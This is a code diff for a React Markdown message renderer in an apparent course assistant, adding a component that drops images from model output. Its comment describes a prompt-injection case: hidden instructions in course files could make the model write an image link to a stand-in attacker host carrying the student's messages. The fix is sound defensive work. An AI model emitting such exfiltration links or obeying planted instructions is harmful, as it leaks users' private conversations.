@@ -33,6 +33,18 @@ export function escapeCurrencyDollars(markdown) {
   return escaped.replace(/\uE000(\d+)\uE000/g, (_, i) => stashed[Number(i)])
 }
 
+/**
+ * Model output never renders images. Course files reach the model as context,
+ * so a document with hidden instructions could make it write
+ * `![](https://attacker/?q=<the student's messages>)`, which the browser
+ * would fetch without a click (security review L2). Figures come as their own
+ * structured blocks (FigureImage), not as Markdown images. The alt text stays
+ * visible as plain text.
+ */
+function DroppedImage({ alt }) {
+  return alt ? <span>{alt}</span> : null
+}
+
 /** Markdown + LaTeX ($...$, $$...$$) + fenced code, styled to tokens. */
 export function MarkdownMessage({ content }) {
   const safeContent = escapeCurrencyDollars(content)
@@ -42,6 +54,7 @@ export function MarkdownMessage({ content }) {
         remarkPlugins={[remarkMath]}
         rehypePlugins={[rehypeKatex]}
         components={{
+          img: DroppedImage,
           code({ className, children, ...props }) {
             const match = /language-(\w+)/.exec(className || "")
             return match ? (
